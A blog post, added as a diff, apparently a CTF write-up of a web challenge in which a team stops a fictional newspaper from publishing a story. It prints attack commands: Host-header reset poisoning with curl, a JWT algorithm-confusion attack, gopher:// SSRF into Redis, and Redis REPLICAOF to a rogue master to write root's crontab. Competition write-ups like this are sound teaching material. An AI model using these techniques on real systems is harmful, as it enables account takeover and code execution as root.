@@ -1,0 +1,106 @@
+export const meta = {
+  title: "The Story That Refused to Die",
+  summary: "The Last Edit, 500 points at the HackerLab 2026 qualifiers: stop a newspaper from publishing a story. It took us three days and more than 50 hours on a Discord call to understand why it kept coming back.",
+  date: "2026-12-02",
+  tags: ["ctf", "web", "redis", "hackerlab"],
+};
+
+We had marked the story as killed. The *Tervalis Herald*'s homepage showed the file as "spiked". Then broadcast time came, and the site announced that a **continuity service** had restored the story. We tried another way, and the same message came back. Then again.
+
+This was The Last Edit, a 500-point web challenge at the HackerLab 2026 qualifiers. It blocked my team and me for at least three days, and we weren't the only team stuck on it. We spent more than 50 hours in our Discord channel working on it.
+
+![Our Discord's General channel, with the call timer at 44 h 32](/img/last-edit-discord.png)
+
+## The task
+
+The *Tervalis Herald* is about to publish "the Varga file", an investigation into the Varelian engineer Mateus Varga. We have to stop it. The description already warned that it wouldn't be easy: the file "seems to have grown a second life, as if someone, somewhere, refused to let this version of the facts die".
+
+![The Tervalis Herald front page: "Le dossier Varga", scheduled for print, with the countdown](/img/last-edit-une.jpg)
+
+## Getting into the newsroom
+
+We knew a journalist's address, `sherlock4821@herald.trv`. The site has a password reset form, and the link in the email is built from the request's `Host` header. A bot, `HeraldMailAgent`, then opens the links it receives. We only had to send the request with our own address as `Host`:
+
+```bash
+curl -H "Host: <our VPN IP>:8000" \
+  --data-urlencode "email=sherlock4821@herald.trv" \
+  http://<instance>:8080/newsroom/reset
+```
+
+A few seconds later, our small HTTP server received the reset token. We were logged in as the journalist.
+
+## Becoming editor without the key
+
+The session is a JWT signed with RS256, and the admin area wants `role: editor`. The server also accepted HS256 tokens, using the RSA public key as the HMAC secret: a classic algorithm confusion. The catch: no route gave us that public key.
+
+We rebuilt it from two tokens. For an RSA signature, `s^e mod n = m`, so `s^e - m` is a multiple of `n`. With two signatures from the same key, their GCD gives `n`, up to a small factor:
+
+```text
+gcd(s1^e - m1, s2^e - m2) = k × n
+```
+
+Then we had to write the key back in the server's exact PEM format, byte for byte, since those bytes are the HMAC secret. With an HS256 token saying `role: editor`, `/newsroom/admin` answered 200.
+
+![The newsroom as editor: the Varga file is "programmé" (scheduled) in the edition's run sheet](/img/last-edit-redaction.jpg)
+
+## Talking to Redis over Gopher
+
+The admin area has a preview that fetches any URL we give it, and it accepts the `gopher://` scheme. ![The admin's "Bibliothèque de pièces" (document library), whose preview service fetches whatever we ask](/img/last-edit-pieces.jpg)
+
+Gopher sends raw bytes to a TCP port, which lets us speak the protocol of Redis, listening locally:
+
+```text
+gopher://127.0.0.1:6379/_PING%0D%0AQUIT%0D%0A
+```
+
+Redis held two keys, `herald:dossier:state` and `herald:deadline`.
+
+## Three days of watching the story come back
+
+That's where we got stuck. Among other things, we tried:
+
+- setting the state back to `spiked` several times per second;
+- writing `spiked` directly into Redis;
+- pushing `herald:deadline` later, then deleting it;
+- removing write rights from the default Redis user, so nothing could change the state any more.
+
+Each time the page looked right, and each time the story came back.
+
+!["Retrait détecté. Le service de continuité rétablira l'édition à la diffusion." (Removal detected. The continuity service will restore the edition at broadcast time.)](/img/last-edit-retrait.jpg)
+ We also looked for hidden keys (`continuity`, `armed`, `snapshot`), tried to load a Redis module (`MODULE LOAD` was disabled), and even tried to crash Redis. Nothing.
+
+We finally understood by watching the application closely, then reading its code once we were root. Everything existed twice. The state was in Redis, and also in Flask's memory, which is why the page could show `spiked` even when Redis refused our writes. The deadline too: the one in Redis was used by the continuity script, and the one that decided the outcome was set in memory at startup. And the "continuity service" was a cron job that restored the story from a backup at broadcast time.
+
+Everything we had done in Redis only changed what users see. We had to disarm the cron job, on the machine.
+
+![The admin area listed the "Service de continuité éditoriale" (editorial continuity service) as armed](/img/last-edit-admin.jpg)
+
+![The newsroom's audit log](/img/last-edit-journal.jpg)
+
+## Writing a crontab with Redis
+
+Redis doesn't run commands. But `CONFIG SET dir` changes its working directory and fails if the folder doesn't exist, which is enough to probe the disk. Pointing it at `/proc/<pid>/cwd` showed that Redis ran as root, in the same container as `busybox-crond`.
+
+The usual trick, `CONFIG SET dbfilename` then `SAVE`, writes a binary Redis dump, which cron rejects. We used replication instead: a Redis replica writes to disk, unchanged, the bytes its master sends. So we ran a fake master that answers the handshake and sends our crontab as the "database":
+
+```text
+CONFIG SET dir /var/spool/cron/crontabs
+CONFIG SET dbfilename root
+REPLICAOF <our VPN IP> 6381
+```
+
+Before that, two wrong targets: `/etc/crontab`, which this BusyBox crond doesn't read, and a line with an extra `root` field, which a user crontab doesn't have.
+
+## The last detail
+
+The final crontab deletes the backup `/srv/backup/dossier-varga.json` and replaces root's crontab with a single harmless line, `SHELL=/bin/sh`. The server checked that the file still exists and no longer mentions `continuity.sh`, so deleting it wasn't enough. A first version wrote a comment, `# continuity disabled`, and the `#` broke the line for BusyBox.
+
+One last trap: our fake database wasn't a real dump, so Redis could wipe its keys during the resync. The state had to be set to `spiked` at the very end. This time, the page said *Publication empêchée* ("publication prevented").
+
+![The Tervalis Herald homepage: "special edition cancelled, the Varga file will not be published"](/img/last-edit-herald.png)
+
+## Afterwards
+
+This flag kept us ahead on the scoreboard for a while, then other teams caught up. I don't remember everything we tried during those three days, and I wish I had taken notes as we went. What stayed with me is that we really had to intercept the story before it was published, and everything that took.
+
+The full writeup, with every command, is on [GitHub](https://github.com/4o4Dude/ctf-writeups/tree/main/hackerlab-2026/qualification/web/the-last-edit).
